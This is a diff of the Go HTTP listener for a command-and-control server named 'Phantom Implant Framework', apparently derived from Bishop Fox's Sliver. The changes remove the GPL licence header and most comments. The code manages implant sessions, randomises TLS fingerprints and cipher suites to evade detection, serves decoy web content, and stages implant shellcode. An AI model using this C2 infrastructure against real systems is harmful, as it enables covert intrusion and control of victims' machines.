@@ -1,22 +1,5 @@
 package c2
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bytes"
@@ -68,8 +51,8 @@ var (
 )
 
 const (
-	DefaultMaxBodyLength       = 2 * 1024 * 1024 * 1024 // 2Gb
-	DefaultMaxUnauthBodyLength = 8 * 1024 * 1024        // 8Mb
+	DefaultMaxBodyLength       = 2 * 1024 * 1024 * 1024
+	DefaultMaxUnauthBodyLength = 8 * 1024 * 1024
 	DefaultHTTPTimeout         = time.Minute
 	DefaultLongPollTimeout     = time.Second
 	DefaultLongPollJitter      = time.Second
@@ -80,7 +63,6 @@ var (
 	serverVersionHeader string
 )
 
-// HTTPSession - Holds data related to a phantom c2 session
 type HTTPSession struct {
 	ID          string
 	ImplantConn *core.ImplantConnection
@@ -89,44 +71,38 @@ type HTTPSession struct {
 	C2Profile   string
 }
 
-// HTTPSessions - All currently open HTTP sessions
 type HTTPSessions struct {
 	active map[string]*HTTPSession
 	mutex  *sync.RWMutex
 }
 
-// Add - Add an HTTP session
 func (s *HTTPSessions) Add(session *HTTPSession) {
 	s.mutex.Lock()
 	defer s.mutex.Unlock()
 	s.active[session.ID] = session
 }
 
-// Get - Get an HTTP session
 func (s *HTTPSessions) Get(sessionID string) *HTTPSession {
 	s.mutex.RLock()
 	defer s.mutex.RUnlock()
 	return s.active[sessionID]
 }
 
-// Remove - Remove an HTTP session
 func (s *HTTPSessions) Remove(sessionID string) {
 	s.mutex.Lock()
 	defer s.mutex.Unlock()
 	delete(s.active, sessionID)
 }
 
-// HTTPHandler - Path mapped to a handler function
 type HTTPHandler func(resp http.ResponseWriter, req *http.Request)
 
-// PhantomHTTPC2 - Holds refs to all the C2 objects
 type PhantomHTTPC2 struct {
 	HTTPServer   *http.Server
-	ServerConf   *clientpb.HTTPListenerReq // Server config (user args)
+	ServerConf   *clientpb.HTTPListenerReq
 	HTTPSessions *HTTPSessions
 	Cleanup      func()
 
-	c2Config []*clientpb.HTTPC2Config // C2 configs
+	c2Config []*clientpb.HTTPC2Config
 }
 
 func (s *PhantomHTTPC2) getServerHeader() string {
@@ -152,11 +128,6 @@ func (s *PhantomHTTPC2) getCookieName(c2ConfigName string) string {
 	return cookies[index].Name
 }
 
-// StartHTTPListener - Start an HTTP(S) listener, this can be used to start both
-//
-//	HTTP/HTTPS depending on the caller's conf
-//
-// TODO: Better error handling, configurable ACME host/port
 func StartHTTPListener(req *clientpb.HTTPListenerReq) (*PhantomHTTPC2, error) {
 	httpLog.Infof("Starting https listener on '%s'", req.Host)
 	server := &PhantomHTTPC2{
@@ -175,7 +146,7 @@ func StartHTTPListener(req *clientpb.HTTPListenerReq) (*PhantomHTTPC2, error) {
 		TLSNextProto: make(map[string]func(*http.Server, *tls.Conn, http.Handler)),
 	}
 	if req.ACME {
-		req.Domain = filepath.Base(req.Domain) // I don't think we need this, but we do it anyways
+		req.Domain = filepath.Base(req.Domain)
 		httpLog.Infof("Attempting to fetch let's encrypt certificate for '%s' ...", req.Domain)
 		acmeManager := certs.GetACMEManager(req.Domain)
 		acmeHTTPServer := &http.Server{Addr: ":80", Handler: acmeManager.HTTPHandler(nil)}
@@ -235,78 +206,64 @@ func getHTTPSConfig(req *clientpb.HTTPListenerReq) *tls.Config {
 		return tlsConfig
 	}
 
-	// Randomize the JARM fingerprint
 	switch util.Intn(4) {
 
-	// So it turns out that Windows by default
-	// disables TLS v1.2 because it's horrible.
-	// So anyways for compatibility we'll specify
-	// a min of 1.1 or 1.0
 
 	case 0:
-		// tlsConfig.MinVersion = tls.VersionTLS13
-		fallthrough // For compatibility with winhttp
+		fallthrough
 	case 1:
-		// tlsConfig.MinVersion = tls.VersionTLS12
-		fallthrough // For compatibility with winhttp
+		fallthrough
 	case 2:
 		tlsConfig.MinVersion = tls.VersionTLS11
 	default:
 		tlsConfig.MinVersion = tls.VersionTLS10
 	}
 
-	// Randomize the cipher suites
 	allCipherSuites := []uint16{
-		tls.TLS_RSA_WITH_RC4_128_SHA,                      //uint16 = 0x0005 1
-		tls.TLS_RSA_WITH_3DES_EDE_CBC_SHA,                 //uint16 = 0x000a 2
-		tls.TLS_RSA_WITH_AES_128_CBC_SHA,                  //uint16 = 0x002f 3
-		tls.TLS_RSA_WITH_AES_256_CBC_SHA,                  //uint16 = 0x0035 4
-		tls.TLS_RSA_WITH_AES_128_CBC_SHA256,               //uint16 = 0x003c 5
-		tls.TLS_RSA_WITH_AES_128_GCM_SHA256,               //uint16 = 0x009c 6
-		tls.TLS_RSA_WITH_AES_256_GCM_SHA384,               //uint16 = 0x009d 7
-		tls.TLS_ECDHE_ECDSA_WITH_RC4_128_SHA,              //uint16 = 0xc007 8
-		tls.TLS_ECDHE_ECDSA_WITH_AES_128_CBC_SHA,          //uint16 = 0xc009 9
-		tls.TLS_ECDHE_ECDSA_WITH_AES_256_CBC_SHA,          //uint16 = 0xc00a 10
-		tls.TLS_ECDHE_RSA_WITH_RC4_128_SHA,                //uint16 = 0xc011 11
-		tls.TLS_ECDHE_RSA_WITH_3DES_EDE_CBC_SHA,           //uint16 = 0xc012 12
-		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA,            //uint16 = 0xc013 13
-		tls.TLS_ECDHE_RSA_WITH_AES_256_CBC_SHA,            //uint16 = 0xc014 14
-		tls.TLS_ECDHE_ECDSA_WITH_AES_128_CBC_SHA256,       //uint16 = 0xc023 15
-		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA256,         //uint16 = 0xc027 16
-		tls.TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256,         //uint16 = 0xc02f 17
-		tls.TLS_ECDHE_ECDSA_WITH_AES_128_GCM_SHA256,       //uint16 = 0xc02b 18
-		tls.TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384,         //uint16 = 0xc030 19
-		tls.TLS_ECDHE_ECDSA_WITH_AES_256_GCM_SHA384,       //uint16 = 0xc02c 20
-		tls.TLS_ECDHE_RSA_WITH_CHACHA20_POLY1305_SHA256,   //uint16 = 0xcca8 21
-		tls.TLS_ECDHE_ECDSA_WITH_CHACHA20_POLY1305_SHA256, //uint16 = 0xcca9 22
+		tls.TLS_RSA_WITH_RC4_128_SHA,
+		tls.TLS_RSA_WITH_3DES_EDE_CBC_SHA,
+		tls.TLS_RSA_WITH_AES_128_CBC_SHA,
+		tls.TLS_RSA_WITH_AES_256_CBC_SHA,
+		tls.TLS_RSA_WITH_AES_128_CBC_SHA256,
+		tls.TLS_RSA_WITH_AES_128_GCM_SHA256,
+		tls.TLS_RSA_WITH_AES_256_GCM_SHA384,
+		tls.TLS_ECDHE_ECDSA_WITH_RC4_128_SHA,
+		tls.TLS_ECDHE_ECDSA_WITH_AES_128_CBC_SHA,
+		tls.TLS_ECDHE_ECDSA_WITH_AES_256_CBC_SHA,
+		tls.TLS_ECDHE_RSA_WITH_RC4_128_SHA,
+		tls.TLS_ECDHE_RSA_WITH_3DES_EDE_CBC_SHA,
+		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA,
+		tls.TLS_ECDHE_RSA_WITH_AES_256_CBC_SHA,
+		tls.TLS_ECDHE_ECDSA_WITH_AES_128_CBC_SHA256,
+		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA256,
+		tls.TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256,
+		tls.TLS_ECDHE_ECDSA_WITH_AES_128_GCM_SHA256,
+		tls.TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384,
+		tls.TLS_ECDHE_ECDSA_WITH_AES_256_GCM_SHA384,
+		tls.TLS_ECDHE_RSA_WITH_CHACHA20_POLY1305_SHA256,
+		tls.TLS_ECDHE_ECDSA_WITH_CHACHA20_POLY1305_SHA256,
 	}
-	// CipherSuites ignores the order of the ciphers, this random shuffle
-	// is truncated resulting in a random selection from all ciphers
 	util.Shuffle(len(allCipherSuites), func(i, j int) {
 		allCipherSuites[i], allCipherSuites[j] = allCipherSuites[j], allCipherSuites[i]
 	})
 	nCiphers := util.Intn(len(allCipherSuites)-8) + 8
 	tlsConfig.CipherSuites = allCipherSuites[:nCiphers]
 
-	// Some TLS 1.2 stacks disable some of the older ciphers like RC4, so to ensure
-	// compatibility we need to make sure we always choose at least one modern RSA
-	// option.
 	modernCiphers := []uint16{
-		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA256,       //uint16 = 0xc027 16
-		tls.TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256,       //uint16 = 0xc02f 17
-		tls.TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384,       //uint16 = 0xc030 19
-		tls.TLS_ECDHE_RSA_WITH_CHACHA20_POLY1305_SHA256, //uint16 = 0xcca8 21
+		tls.TLS_ECDHE_RSA_WITH_AES_128_CBC_SHA256,
+		tls.TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256,
+		tls.TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384,
+		tls.TLS_ECDHE_RSA_WITH_CHACHA20_POLY1305_SHA256,
 	}
 
 	found := false
 	for _, cipher := range tlsConfig.CipherSuites {
 		if util.Contains(modernCiphers, cipher) {
-			found = true // Our random selection contains a modern cipher, do nothing
+			found = true
 			break
 		}
 	}
 	if !found {
-		// We are lacking at least one modern RSA option, so randomly enable one
 		tlsConfig.CipherSuites = append(tlsConfig.CipherSuites, modernCiphers[util.Intn(len(modernCiphers))])
 	}
 
@@ -319,7 +276,6 @@ func getHTTPSConfig(req *clientpb.HTTPListenerReq) *tls.Config {
 func (s *PhantomHTTPC2) loadServerHTTPC2Configs() *clientpb.HTTPC2Configs {
 
 	ret := clientpb.HTTPC2Configs{}
-	// load config names
 	httpc2Configs, err := db.LoadHTTPC2s()
 	if err != nil {
 		httpLog.Errorf("Failed to load http configuration names from database %s", err)
@@ -400,7 +356,6 @@ func getEncoder(reqURL *url.URL, c2config *clientpb.HTTPC2Config) (phantomEncode
 	if c2config != nil {
 		nonces, err = getNoncesFromURL(reqURL, c2config.ImplantConfig.NonceQueryLength)
 	} else {
-		// anonymous handler calling, we don't know the expected nonce length
 		nonces, err = getNoncesFromURL(reqURL, 0)
 	}
 
@@ -434,7 +389,6 @@ func loggingMiddleware(next http.Handler) http.Handler {
 	})
 }
 
-// DefaultRespHeaders - Configures default response headers
 func (s *PhantomHTTPC2) DefaultRespHeaders(next http.Handler) http.Handler {
 	return http.HandlerFunc(func(resp http.ResponseWriter, req *http.Request) {
 		var (
@@ -442,10 +396,8 @@ func (s *PhantomHTTPC2) DefaultRespHeaders(next http.Handler) http.Handler {
 			err     error
 		)
 
-		// Check if the requests matches an existing session
 		httpSession := s.getHTTPSession(req)
 		if httpSession != nil {
-			// find correct c2 profile
 			profile, err = db.LoadHTTPC2ConfigByName(httpSession.C2Profile)
 			if err != nil {
 				httpLog.Debugf("Failed to resolve http profile %s", err)
@@ -467,7 +419,6 @@ func (s *PhantomHTTPC2) DefaultRespHeaders(next http.Handler) http.Handler {
 				resp.Header().Set(header.Name, header.Value)
 			}
 		} else {
-			// for anonymous requests user server-wide defaults
 			for _, header := range serverConfig.HTTPDefaults.Headers {
 				if 0 < header.Probability && header.Probability < 100 {
 					roll := util.Intn(99) + 1
@@ -497,7 +448,6 @@ func (s *PhantomHTTPC2) websiteContentHandler(resp http.ResponseWriter, req *htt
 }
 
 func (s *PhantomHTTPC2) defaultHandler(resp http.ResponseWriter, req *http.Request) {
-	// Request does not match the C2 profile so we pass it to the static content or 404 handler
 	if s.ServerConf.Website != "" {
 		httpLog.Infof("Serving static content from website %v", s.ServerConf.Website)
 		err := s.websiteContentHandler(resp, req)
@@ -509,10 +459,8 @@ func (s *PhantomHTTPC2) defaultHandler(resp http.ResponseWriter, req *http.Reque
 	resp.WriteHeader(http.StatusNotFound)
 }
 
-// [ HTTP Handlers ] ---------------------------------------------------------------
 func (s *PhantomHTTPC2) mainHandler(resp http.ResponseWriter, req *http.Request) {
 
-	// Check if the requests matches an existing session
 	httpSession := s.getHTTPSession(req)
 	if httpSession != nil {
 		s.authenticatedHandler(resp, req, httpSession)
@@ -524,7 +472,6 @@ func (s *PhantomHTTPC2) mainHandler(resp http.ResponseWriter, req *http.Request)
 }
 
 func (s *PhantomHTTPC2) authenticatedHandler(resp http.ResponseWriter, req *http.Request, session *HTTPSession) {
-	// Poll, session and close requests
 	c2Config, err := db.LoadHTTPC2ConfigByName(session.C2Profile)
 	if err != nil {
 		httpLog.Debugf("Failed to resolve http profile %s", err)
@@ -543,14 +490,12 @@ func (s *PhantomHTTPC2) authenticatedHandler(resp http.ResponseWriter, req *http
 		s.pollHandler(resp, req, session, encoder)
 		return
 	} else {
-		// unsupported http method
 		s.defaultHandler(resp, req)
 		return
 	}
 }
 
 func (s *PhantomHTTPC2) anonymousHandler(resp http.ResponseWriter, req *http.Request) {
-	// start session and staging requests
 
 	encoder, err := getEncoder(req.URL, nil)
 	if err != nil {
@@ -765,7 +710,6 @@ func (s *PhantomHTTPC2) closeHandler(resp http.ResponseWriter, req *http.Request
 	resp.WriteHeader(http.StatusAccepted)
 }
 
-// stagerHandler - Serves the phantom shellcode to the stager requesting it
 func (s *PhantomHTTPC2) stagerHandler(resp http.ResponseWriter, req *http.Request) {
 
 	var (
@@ -810,7 +754,7 @@ func (s *PhantomHTTPC2) getHTTPSession(req *http.Request) *HTTPSession {
 			return httpSession
 		}
 	}
-	return nil // No valid cookie names
+	return nil
 }
 
 func newHTTPSession() *HTTPSession {
@@ -820,7 +764,6 @@ func newHTTPSession() *HTTPSession {
 	}
 }
 
-// newHTTPSessionID - Get a 128bit session ID
 func newHTTPSessionID() string {
 	buf := make([]byte, 16)
 	rand.Read(buf)
@@ -834,7 +777,6 @@ func getRemoteAddr(req *http.Request) string {
 		if xForwardedFor != "" {
 			ips := strings.Split(xForwardedFor, ",")
 			if len(ips) > 0 {
-				// Extracts original client ip address
 				ipAddress = strings.TrimSpace(ips[0])
 			} else {
 				ipAddress = xForwardedFor
@@ -845,8 +787,6 @@ func getRemoteAddr(req *http.Request) string {
 		return req.RemoteAddr
 	}
 
-	// Try to parse the header as an IP address, as this is user controllable
-	// input we don't want to trust it.
 	ip := net.ParseIP(ipAddress)
 	if ip == nil {
 		httpLog.Warn("Failed to parse X-Header as ip address")
